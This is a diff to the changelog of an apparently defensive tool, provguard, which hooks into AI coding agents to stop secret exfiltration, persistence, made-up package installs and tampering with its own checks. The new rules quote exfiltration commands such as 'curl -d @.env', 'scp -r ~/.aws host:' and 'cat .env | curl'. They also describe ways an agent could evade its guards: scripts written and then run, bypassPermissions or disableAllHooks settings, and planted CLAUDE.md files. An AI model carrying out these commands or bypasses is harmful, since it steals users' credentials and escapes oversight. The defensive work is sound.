@@ -3,6 +3,15 @@
 ## Unreleased
 
 ### Added
+- **Phase 1 results** (`docs/RESULTS.md`): live runs with Claude Haiku, Sonnet and Opus, a held-out attack set, a regex deny-list baseline, and a larger package-name study.
+- `bench/heldout/`: 20 attacks and 15 normal tasks written by an author who never saw provguard's rules. `provguard bench --dir D` runs any such folder; `--origin URL` and `--trust-owner NAME` replay cases in a third-party repo.
+- `provguard bench --profiles regex` runs a regex deny-list baseline (`internal/baseline`), in replay and live mode; `--profiles off` runs live with no guard.
+- Live benchmark runs are self-contained: each run writes its own project hooks that run the current binary and starts `claude` with `--setting-sources project --strict-mcp-config`. Before, a live run used whatever hooks the user had installed. Live results record the model and the end of the agent's reply.
+- New rule `secret_upload` (ask; strict: block), in any session: one call that reads a secrets file, folder or table and uploads it (`scp -r ~/.aws host:`, `curl -d @.env`, `sqlite3 db 'select … from secrets' | curl -d @-`). Using a secret (`source .env && curl -H "Authorization: $KEY" …`) does not count.
+- New rule `persist_egress` (ask; strict: block), in any session: saving code that sends data out each time it runs — a git alias starting with `!`, a git hook, shell rc file or CI file that calls `curl`.
+- Commands that run a file (`sh x.sh`, `python x.py`, `make`, `npm install`, `npm run x`) are checked with the commands inside that file: shell scripts, Makefile recipes, `package.json` scripts (the install hooks for an install), and Python/Node/Ruby code. Writing a script and then running it is no longer a way around the checks.
+- Adding an install hook (`preinstall`, `install`, `postinstall`, `prepare`) to `package.json` is a lasting change, like a git hook.
+- A `<script src>` or `<iframe src>` added to a page counts as remote code (asks in an untrusted session).
 - `provguard sessions` lists recent sessions with their trust icon, short id, title and folder. `status`, `explain` and `reset` show the session's title and folder too. Before, they showed only the id, and with several sessions open it was not clear which one you saw. A hook now saves the working folder and the title (without the icon) in the session record at each prompt.
 - `latest` now means the newest session in the current folder (or a folder above or below it), else the newest of all. Before, it was the newest of all, often another project's session. A session can also be named by the start of its id (`provguard explain 78d5`).
 - **Dependency gate** (opt-in: `provguard config package-check on`). Package names that the agent installs or runs with `npm`, `pnpm`, `yarn`, `bun`, `npx`, `pip`, `uv`, `uvx`, `pipx`, `poetry` or `cargo` are looked up on npm, PyPI or crates.io. A name the registry does not know is blocked, because the agent may have made it up (slopsquatting). A package first published under 30 days ago needs your approval (strict: blocked). This works in clean sessions too. Answers are cached for 24 hours. A registry that does not answer within 3 seconds lets the call run. Calls that use a private registry or mirror, and `npx` of a binary already in `node_modules`, are skipped.
@@ -19,6 +28,7 @@
 - Package manager files: a Scoop bucket in this repository (`scoop bucket add provguard https://github.com/durgavarapraveen/provguard`), a Homebrew formula for the tap, and winget manifests. `scripts/packaging.sh` writes all three from a release's `SHA256SUMS`.
 - The three manifests for v0.5.2 are now in the repository: `bucket/provguard.json` (the Scoop bucket is live), `packaging/homebrew/provguard.rb` for the tap, and `packaging/winget/0.5.2/` for microsoft/winget-pkgs. The README lists `brew install`, `scoop install` and `winget install`. (#33, #34, #35)
 
+
 - **Security gaps closed** (#47, `docs/THREAT_MODEL.md`):
   - A repo whose `.claude/settings.json` sets `disableAllHooks` is now reported by any session that works in it — the folder it starts in, and every repo a call reaches into, once per repo. Before, only `provguard doctor` and an agent's own `git clone` found it, so a repo you cloned yourself went unnoticed. (W1)
   - Instruction files (`CLAUDE.md`, `AGENTS.md`, …) are checked on every call in the folders that call touches, not only at session start in the repo root and the starting folder. A `CLAUDE.md` in a subfolder the agent reaches, and one changed during the session, are read too; each file is checked once per content. (W2)
@@ -30,6 +40,13 @@
 - Install commands name only their packages: option values (`npm --prefix web install x`, `cargo install --root dir x`, `uv add --group dev x`) no longer count as package names, and `npx -p pkg`, `uvx --from pkg` and `pipx run pkg` name the package they run. `cargo add` now counts as a package install.
 
 ### Fixed
+- A shell call that reads secrets itself (`cat .env | curl …`) in an untrusted session was allowed: the secret label was set only after the call. It now counts for the lethal-trifecta rule.
+- Reading a file of a third-party repo with `cat`, `head`, `tail` or `Get-Content` did not mark the session untrusted; only the Read tool did.
+- `node -e` code that loads `http`, `https`, `net`, `tls`, `dgram` or `dns` with `require` or `import` was not seen as network access.
+- Self-protection now covers the permission mode in agent settings: setting `defaultMode` (for example `bypassPermissions`), `skipDangerousModePermissionPrompt`, or an allow rule for a whole tool (`Bash`, `Bash(*)`) in `.claude/settings*.json` is blocked. Narrow rules (`Bash(npm test:*)`) stay editable.
+- `scp` and `sftp` sinks name the remote host, not a local path with a dot in it.
+- `curl -d @.env` is seen as a read of `.env`.
+- Credential folders (`~/.aws`, `~/.ssh`, `~/.gnupg`, `~/.kube`, `~/.docker`) count as secret paths when named whole.
 - `provguard check` now runs the package check, as the hook does. Before, it said "allowed" for a made-up package name that the hook blocks. A failed lookup shows as a note. (#42)
 - `provguard check`, and the audit log of MCP terminal tools and Cursor's Shell, listed a sink twice when the Bash and PowerShell readings of a command found the same one (`npm install x`). (#43)
 - A `git push` of the repository's own test files was denied as `secret_in_push`. Reading or editing a test file fingerprinted the placeholder tokens in it, so the push that carried that very file matched one. A token in a test file that looks fake (`ghp_a1B2a1B2…`, `AKIAEXAMPLE…`) is no longer fingerprinted; a random-looking one in the same file still is, because it may be a real token committed by mistake. (#44)
